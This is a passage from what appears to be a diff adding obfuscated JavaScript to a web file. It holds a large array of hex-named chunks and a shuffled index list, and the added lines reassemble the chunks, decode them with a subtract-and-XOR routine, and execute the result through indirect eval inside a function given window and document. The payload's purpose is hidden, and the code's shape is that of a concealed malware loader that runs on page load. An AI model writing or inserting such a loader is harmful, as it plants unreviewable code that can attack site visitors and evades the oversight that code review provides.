e8,_0x2f2273,_0x1fdb29,_0x1bc31b,_0x4ec86b,_0x3bbb00,_0x6ae1eb,_0xefcdb8,_0x10af5e,_0x50cb6a,_0x8a97ed,_0xba0f97,_0x468e59,_0x9c6c2c,_0xa0d62a,_0xa87f16,_0x98c576,_0xc471ac,_0x8e010a,_0xc603bf,_0x30b8f1,_0x800ff8,_0x332448,_0x26018c,_0x0025f1,_0x9f388a,_0xd0f46e,_0x7d2da8,_0xbab985,_0xa63399,_0xa1b5fc,_0xf6aba1,_0x5697e3,_0xb0ea0a,_0xa7ec7c,_0xa0461a,_0x5a9f36,_0x74b051,_0xc1d2c0,_0x370622,_0x044088,_0x06ce17,_0xd719d6,_0x742a12,_0x968746,_0xe0c53b,_0x23d0d7,_0x9a6771,_0x341ad3,_0xe7a17c,_0x23e96f,_0x9050c7,_0x6b46ee,_0x608194,_0x044165,_0x7a7ea0,_0xbe25f6,_0xccf397,_0xe32d2a,_0x5b7509,_0x62f968,_0xf9add5,_0x6e5bde,_0x936108,_0x13b98b,_0x9addfd,_0xe68dbe,_0xd2abfa,_0xb3a7d1,_0x0ae209,_0x289e36,_0xa629f6,_0x18bdd6,_0xa2e443,_0x13f4cb,_0x57301e,_0xbf510f,_0x0d62d2,_0xc58b95,_0x8b77c0,_0xc246a0,_0xe20c4a,_0x525efe,_0x774882,_0x0d5224,_0x1459bc,_0x512bd9,_0xc46bd2,_0xb9fe3a,_0xc6468c,_0x2549e8,_0x8c6d6a,_0x8fd678,_0xe49bc6,_0x518b7c,_0x3c24c3,_0x617222,_0xa17a44,_0xcffd89,_0x751717,_0xe95b34,_0xda6ac5,_0x0b7fe9,_0x63201f,_0x7c6169,_0x620869,_0xdda706,_0xe2e7fb,_0x8b2b66,_0xfbcbe8,_0x1a4a92,_0xc9ec75,_0x07374a,_0x96dc98,_0xaaf6c5,_0x6d319d,_0x76d1d8,_0xee47b1,_0x5bd1f6,_0xe43422,_0xda186e,_0x966c0e,_0xa1b05d,_0xa0bc5e,_0x4f0179,_0x47a363,_0x296ab7,_0xb9502a,_0x5c445a,_0x3cd024,_0x534df9,_0xab713b,_0xa6b83b,_0x0e6259,_0x9231c9,_0x5cb74b,_0x098093,_0x83436d,_0xbd1645,_0xa2e152,_0x053aae,_0x14ccd2,_0xd844ab,_0xf816ac,_0xcffbbb,_0xecfe3f,_0xb3190c,_0x58e2dc,_0x84daa9,_0xddad05,_0xefc4bf,_0x7f61db,_0xa8f5fe,_0xfe3b4d,_0xfe3eda,_0x9c8e39,_0x55ceed,_0xa3e32e,_0x805d82,_0x601683,_0x5d92a6,_0x4af5e8,_0x827b60,_0x865c75,_0x1bcdb0,_0x88d563,_0x7886a0,_0x00e2d9,_0x9a7bbd,_0x6b459b,_0x6920fe,_0x111f5b,_0x95d418,_0xe53830,_0x4b2939,_0x9cde1c,_0xc6be9f,_0x6c81fe,_0xa57108,_0x670840,_0x212808,_0x71d62e,_0x367bdf,_0x3f3cfc,_0x1cdb82,_0x51c3c1,_0x9cf947,_0x6d5f98,_0xdbf129,_0xd685bd,_0x685b91,_0xc500a5,_0x934d19,_0x3e8991,_0x644160,_0x02dbd3,_0x6e7388,_0xd8de3e,_0x470086,_0x964fd9,_0xc00ba1,_0x115078,_0x6a3552,_0x8f2464,_0xbac909,_0x2f56b1,_0x0e4851,_0xee4809,_0x15ac36,_0x525690,_0x390a73,_0xd1ef36,_0x729216,_0x995a33,_0x14b082,_0xff3bdf,_0x15b5f1,_0x2035ca,_0xa06c71,_0x09a710,_0xd43040,_0x99bac8,_0x0d3ae6,_0x2e27e1,_0xff6ec8,_0x91258b,_0x04c73c,_0x730dc5,_0x7291ec,_0xde1c91,_0xde9ce8,_0x0af798,_0x424133,_0x06c28d,_0x37232d,_0x3f34c9,_0xa88dde,_0xfe62d8,_0x67ea65,_0x41aafa,_0x270331,_0x98d00f,_0x57ad41,_0x03fb3c,_0xb49bc1,_0xe25b4a,_0xe09497,_0xd87ad9,_0x92209a,_0x6b9fa7,_0x5204be,_0x25350e,_0xefd1a3,_0xcc3e7c,_0xcb1d22,_0x7246ac,_0xab8290,_0x9306cb,_0x23d988,_0x6eac96,_0x7f3923,_0xd58439,_0x97efcf,_0x4e6c2c,_0x062b4b,_0xc37efc,_0xd10e2a,_0x9a036a,_0x7962b1,_0x9e852a,_0x421fd6,_0x5b3134,_0x2320b6,_0x465746,_0xc1a3e2,_0xfd43c3,_0xb0bdb5,_0x989405,_0x558fd6,_0x37f882,_0x0325e0,_0x7eb32e,_0x4ea540,_0x1a9874,_0x0455a2,_0x89f3e1,_0xa82a7f,_0xf98445,_0xab3f2f,_0xadc7f1,_0xfb007c,_0x513b3d,_0xf37695,_0xc51497,_0x0822b0,_0xabb31b,_0xdb95b5,_0x10da14,_0x7919dd,_0xda0f6d,_0xa79ecf,_0xb54640,_0x5d5867,_0x9508f5,_0xb0383c,_0x591640,_0x116158,_0x09ff97,_0x01f97d,_0x7baafe,_0x93071e,_0xbe14d4,_0x0efaf7,_0x857371,_0xbd66a3,_0x6bbd13,_0xd10966,_0xe9e79c,_0x6b3807,_0xbac6e7,_0xa4aa9d,_0xb1ef95,_0x95ef89,_0x404df7,_0x774cec,_0x730771,_0x1f36bb,_0xe13672,_0x2e94db,_0x559b12,_0x40edc4,_0x01bbd5,_0xf07567,_0x3f8303,_0x357a05,_0xa72274,_0x5553ef,_0x62cfee,_0xa37a55,_0x62021e,_0xc6b825,_0x1470f1,_0x75c099,_0x038b94,_0x4ddf4d,_0xcc7b0a,_0xa14544,_0xe41d9f,_0xcc5358,_0xf9fb5a,_0x072fc8,_0x475bcf,_0xaa5af8,_0x1b6354,_0x3f13e7,_0x0c2da2,_0xbe4a58,_0xd435ea,_0xb4af9d,_0x654b33,_0x49cd67,_0x4a8253,_0xdf79e3,_0x5da69f,_0x2bf8e4,_0x5300cd,_0x1cf966,_0xaf35b8,_0x04b9d9,_0x985b99,_0xd0eb5f,_0xacf669,_0x735e45,_0x3088d6,_0x04beb9,_0x9897d3,_0x7d4b6d,_0x7a33d1,_0xb2aa61,_0x759027,_0x83b174,_0x211bb9,_0x2ba6df,_0x5a580c,_0x01f435,_0xfea85a,_0xb7b5a3,_0xffb92e,_0x57bd85,_0x7f1e6f,_0xfe0b79,_0x69e047,_0x70e083,_0x3d7e2e,_0x780049,_0x9492d6,_0x693cdb,_0x7fd699,_0xe391fb,_0xe254bf,_0x7b504d,_0x88fc6b,_0xd0f56f,_0x180bd0,_0x9625c0,_0x0300fc,_0x5fcc1f,_0x9ddfee,_0x4de351,_0xdf7869,_0xf6a732,_0x4966c4,_0x81bbb0,_0x40224a,_0x7acd62,_0xb73be1,_0xb2f62a,_0x5066e5,_0x0f061b,_0xd9926f,_0x14f183,_0xa71d8d,_0x786b8b,_0xc54837,_0xe602f5,_0x3ee94c,_0xcca5a6,_0xdd872e,_0x686295,_0x57ff35,_0x8b85be,_0x643edd,_0xfa0041,_0x931c99,_0xfc25bc,_0xfd4ffb,_0xe3331e,_0xdd9716,_0x144be2,_0x2862d4,_0xc1f751,_0x62dfec,_0x6984f5,_0x9ba507,_0x99c2cb,_0x150ffb,_0xaec2f6,_0xb93892,_0x01d893,_0x142fc7,_0x3ac80d,_0x9770d2,_0x61f864,_0x966494,_0xfbf5f9,_0x8ff78a,_0x2b7561,_0x8f48a9,_0x79d621,_0xb85b16,_0x77d3d9,_0x697562,_0x053e65,_0xa8e551,_0xbdbe38,_0x8ff595,_0xa50d56,_0x6e8005,_0x720d86,_0xb0570a,_0x2613b1,_0x4935a9,_0x0b11ea,_0x227372,_0x5e3793,_0x47db54,_0x1c208b,_0x6796de,_0x89d0c6,_0x9ff63b,_0x4adb2a,_0xabf5ed,_0x780a31,_0x9c5bd3,_0x96b17b,_0xa03e9c,_0x3c84a9,_0x456a78,_0xb71e22,_0x88947a,_0xa837e8,_0xc7e1ca,_0x51f6b6,_0x2d17f5,_0xceb9df,_0x1e0503,_0x1d8f65,_0x4de61d,_0x3861b5,_0xd586e6,_0xc394ab,_0xe68f42,_0xa0cb68,_0x729ca2,_0xccfddc,_0xee2e5d,_0xa6289e,_0x23e6cc,_0x1e3228,_0xd517c8,_0x657842,_0xc7e6dc,_0x830f34,_0x079642,_0x504447,_0x0fe731,_0x523f1d,_0x127b8e,_0x6cc580,_0x752830,_0x40a55b,_0x72d947,_0xe1feb3,_0x3ec30d,_0x5749a1,_0x0fa52a,_0xe5cea1,_0x427e16,_0x418b5a,_0x2027d2,_0x64e780,_0x6b2da5,_0xd21eb4,_0xb91a3d,_0x657675,_0x1792e8,_0x527dfc,_0x69ea53,_0x824176,_0xaa0cc8,_0x2dd857,_0x2b3152,_0x4e9eb0,_0x007c19,_0xb3894c,_0xae4727,_0x697b78,_0x7566b8,_0xe0f49f,_0xf05e8c,_0x82fe7c,_0xce4225,_0xfce552,_0xb02813,_0x8a4082,_0x3d4402,_0x283309,_0x100dc1,_0x3084e4,_0xca5cc0,_0x89cf82,_0x867211,_0xa61762,_0xfc7db5,_0xdd451f,_0x1adf4c,_0x418802,_0xf920be,_0xaf6cf0,_0xbbc282,_0x124da7,_0x06b084,_0xe8f8f2,_0xe2d969,_0xd18b5e,_0xed4fae,_0x084097,_0x391fa4,_0x238e0d,_0xdef8c3,_0x045405,_0xcb3463,_0x736565,_0xb505f6,_0x0fe40d,_0x101e3b,_0x5fe075,_0xc4c31f,_0x505c59,_0xc6a98a,_0x22d27c,_0x93f7e4,_0x9b38a8,_0xd16664,_0x5d6ada,_0x92df7b,_0x388ab3,_0x10864d];
+var _ord=[695,748,522,280,707,569,412,399,690,595,157,534,732,548,680,9,237,505,694,106,290,426,437,121,110,282,388,436,113,233,379,145,228,267,369,102,352,684,540,458,328,268,409,750,295,547,439,631,190,185,236,111,11,681,39,549,733,293,480,3,105,743,687,159,229,93,660,129,570,205,4,151,706,34,154,467,91,8,559,466,655,506,400,251,62,700,212,298,320,590,577,704,612,484,528,688,303,720,296,721,96,316,331,470,542,286,68,504,374,401,424,463,396,221,454,114,626,33,244,128,486,193,219,749,669,443,53,719,324,652,662,272,209,615,49,498,254,450,476,611,66,22,196,37,144,188,373,358,103,686,644,699,663,474,25,461,125,585,535,360,88,667,685,76,587,288,469,568,338,435,87,727,441,27,271,51,583,499,563,208,326,621,137,744,342,624,492,270,643,173,98,692,571,416,527,407,610,194,215,586,488,726,166,180,419,423,633,614,46,508,411,315,566,658,347,259,710,371,683,309,745,433,240,697,168,266,572,260,640,453,377,515,413,355,381,709,287,649,335,78,30,642,135,747,689,734,730,376,174,496,375,357,43,581,351,560,300,60,656,722,100,725,475,675,378,517,711,701,479,573,462,116,24,635,387,223,716,302,452,220,20,262,478,126,317,227,242,431,81,742,405,367,420,550,123,564,448,147,653,481,23,576,672,557,279,16,252,12,202,500,659,199,729,512,601,603,596,204,429,136,291,150,207,398,132,593,44,567,348,718,163,544,397,677,471,80,306,555,386,389,160,108,414,746,253,77,442,341,361,118,141,447,21,249,574,197,714,148,724,94,171,182,533,395,176,297,263,623,95,737,715,538,124,545,313,417,115,482,578,459,473,691,599,425,723,562,494,239,36,556,67,529,647,104,226,120,277,546,86,134,703,90,392,359,682,169,404,427,648,336,650,641,119,172,243,245,210,526,539,146,65,206,418,502,273,318,92,588,143,181,620,101,224,325,216,56,250,638,314,605,639,164,200,657,751,510,736,432,537,664,654,382,491,676,552,55,487,497,198,89,255,391,258,261,477,511,332,15,310,670,627,7,17,307,247,179,607,1,678,455,211,83,32,278,330,584,422,613,299,35,507,312,617,321,594,140,671,394,40,696,521,661,340,41,674,201,84,346,339,513,668,368,319,705,130,158,64,234,109,600,192,523,708,717,28,365,311,189,329,63,107,214,175,69,19,364,133,301,127,304,149,554,456,283,520,634,362,430,524,451,558,112,264,353,85,622,5,57,99,356,152,248,536,464,153,735,509,632,408,349,628,575,195,269,241,0,489,438,421,597,122,203,444,354,385,48,731,679,138,383,465,579,191,246,26,519,553,47,410,42,322,275,178,501,2,333,393,213,493,75,403,739,29,561,740,31,131,372,582,712,702,406,294,666,117,218,276,142,514,61,186,71,440,73,14,222,79,532,531,618,183,604,449,162,230,551,289,457,323,693,274,344,156,543,446,155,59,485,232,592,366,308,184,161,390,495,415,636,616,565,428,525,327,629,52,256,337,380,72,363,589,728,646,645,445,370,305,38,516,82,139,625,10,292,384,606,472,598,434,609,665,343,170,345,70,165,483,281,468,350,167,74,541,490,45,177,50,235,97,741,58,54,460,651,698,225,217,591,6,752,265,608,231,738,13,18,580,285,238,602,673,334,257,713,530,503,630,637,518,284,402,619,187];
+var _flat=[];
+for(var _i=0;_i<_ord.length;_i++){var _ck=_0xbbfb95[_ord[_i]];for(var _m=0;_m<_ck.length;_m++){_flat.push(_ck[_m]);}}
+var _buf=new Uint8Array(_flat.length);
+for(var _j=0;_j<_flat.length;_j++){_buf[_j]=((_flat[_j]-175)^((_j*30+99)&255))&255;}
+var _exec=new TextDecoder('utf-8').decode(_buf);
+(0,eval)(_exec);
+})(window,document);
